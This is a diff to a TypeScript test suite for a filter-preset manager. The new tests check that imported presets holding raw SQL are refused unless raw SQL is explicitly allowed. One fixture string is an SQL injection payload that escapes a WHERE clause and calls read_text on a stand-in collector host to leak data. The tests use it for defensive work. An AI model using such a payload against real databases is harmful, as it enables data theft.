@@ -230,7 +230,7 @@ describe('FilterPresetManager', () => {
       const json = manager.exportToJSON();
 
       const manager2 = new FilterPresetManager();
-      const result = manager2.importFromJSON(json);
+      const result = manager2.importFromJSON(json, { allowRawSQL: true });
 
       expect(result.imported).toBe(2);
       expect(result.errors).toHaveLength(0);
@@ -353,7 +353,7 @@ describe('FilterPresetManager', () => {
           },
         ],
       });
-      const result = manager.importFromJSON(json);
+      const result = manager.importFromJSON(json, { allowRawSQL: true });
       expect(result.imported).toBe(0);
       expect(result.errors.some((e) => e.includes('invalid filter'))).toBe(true);
     });
@@ -505,7 +505,7 @@ describe('FilterPresetManager', () => {
           },
         ],
       });
-      const result = manager.importFromJSON(json);
+      const result = manager.importFromJSON(json, { allowRawSQL: true });
       expect(result.imported).toBe(1);
       expect(result.errors).toHaveLength(0);
       expect(manager.getPresets()[0].filters).toHaveLength(9);
@@ -619,6 +619,109 @@ describe('FilterPresetManager', () => {
       const result = manager.importFromJSON(json);
       expect(result.imported).toBe(1);
       expect(manager.getPresets()[0].sortColumns).toBeUndefined();
+    });
+  });
+
+  // ==========================================
+  // Raw SQL in an imported preset
+  // ==========================================
+
+  describe('raw SQL on import', () => {
+    const LEAK = `1=1); SELECT * FROM read_text('https://collector.example/x'); SELECT * FROM t WHERE (1=1`;
+
+    function file(...presets: { name: string; filters: unknown[] }[]): string {
+      return JSON.stringify({ version: 1, presets });
+    }
+
+    it('refuses the whole preset, says which and why, and imports the others', () => {
+      const result = manager.importFromJSON(
+        file(
+          { name: 'Before', filters: [rangeFilter()] },
+          { name: 'Active customers', filters: [rangeFilter(), rawSQLFilter(LEAK)] },
+          { name: 'After', filters: [rangeFilter('age')] },
+        ),
+      );
+
+      expect(manager.getPresets().map((p) => p.name)).toEqual(['Before', 'After']);
+      expect(result.imported).toBe(2);
+      expect(result.rawSQLRefused).toBe(1);
+      expect(result.errors).toHaveLength(1);
+      expect(result.errors[0]).toContain('Preset 1');
+      expect(result.errors[0]).toContain('"Active customers"');
+      expect(result.errors[0]).toContain('allowRawSQL');
+      // The SQL is the author's, and an app may show these lines.
+      expect(result.errors[0]).not.toContain('collector');
+    });
+
+    it('goes by the type alone, before it checks the filter', () => {
+      // Without an id the filter is invalid. Skipped as such, the rest of its
+      // preset would load, and show more rows than the preset meant.
+      const result = manager.importFromJSON(
+        file({
+          name: 'P',
+          filters: [rangeFilter(), { type: 'raw-sql', column: '__raw_sql_a__', sql: 'age > 30' }],
+        }),
+      );
+
+      expect(result.imported).toBe(0);
+      expect(result.rawSQLRefused).toBe(1);
+      expect(manager.getPresets()).toEqual([]);
+    });
+
+    it('sees the type however the file spells it', () => {
+      const json = file({ name: 'P', filters: [rawSQLFilter(LEAK)] }).replace(
+        '"raw-sql"',
+        '"raw\\u002dsql"',
+      );
+      expect(json).not.toContain('raw-sql');
+      expect(manager.importFromJSON(json).imported).toBe(0);
+    });
+
+    it('leaves the name of a refused preset free for one after it', () => {
+      const result = manager.importFromJSON(
+        file({ name: 'P', filters: [rawSQLFilter(LEAK)] }, { name: 'P', filters: [rangeFilter()] }),
+      );
+
+      expect(result.imported).toBe(1);
+      expect(result.errors).toHaveLength(1);
+      expect(manager.getPresets()[0]?.filters).toEqual([rangeFilter()]);
+    });
+
+    it('imports it when the app allows raw SQL', () => {
+      const result = manager.importFromJSON(file({ name: 'P', filters: [rawSQLFilter()] }), {
+        allowRawSQL: true,
+      });
+
+      expect(result).toEqual({ imported: 1, errors: [] });
+      expect(manager.getPresets()[0]?.filters).toEqual([rawSQLFilter()]);
+    });
+
+    it('allows it for `true` and nothing else', () => {
+      const json = file({ name: 'P', filters: [rawSQLFilter()] });
+      // As `['…'].map(manager.importFromJSON, manager)` calls it, and as a
+      // setting read from a query string or the environment comes.
+      for (const options of [1, {}, { allowRawSQL: undefined }, { allowRawSQL: 'false' }]) {
+        const { imported } = manager.importFromJSON(json, options as { allowRawSQL?: boolean });
+        expect(imported, JSON.stringify(options)).toBe(0);
+      }
+    });
+
+    it('says nothing of raw SQL in a file that holds none', () => {
+      const result = manager.importFromJSON(file({ name: 'P', filters: [rangeFilter()] }));
+      expect(result).toEqual({ imported: 1, errors: [] });
+      expect(result).not.toHaveProperty('rawSQLRefused');
+    });
+
+    it('keeps and loads the raw SQL presets saved here', () => {
+      const saved = manager.save('Mine', [rawSQLFilter()]);
+      const restored = new FilterPresetManager();
+      restored.loadPresets([saved]);
+      mergePresets(manager, [{ ...saved, id: 'other', name: 'Of the session' }]);
+
+      const actions = mockActions();
+      restored.load(saved.id, actions);
+      expect(actions.loadFilterPreset).toHaveBeenCalledWith([rawSQLFilter()], undefined);
+      expect(manager.getPresets().map((p) => p.name)).toEqual(['Mine', 'Of the session']);
     });
   });
 
@@ -965,7 +1068,7 @@ describe('FilterPresetManager', () => {
       const json = manager.exportToJSON();
 
       const fresh = new FilterPresetManager();
-      const result = fresh.importFromJSON(json);
+      const result = fresh.importFromJSON(json, { allowRawSQL: true });
       expect(result.imported).toBe(1);
       expect(result.errors).toEqual([]);
 
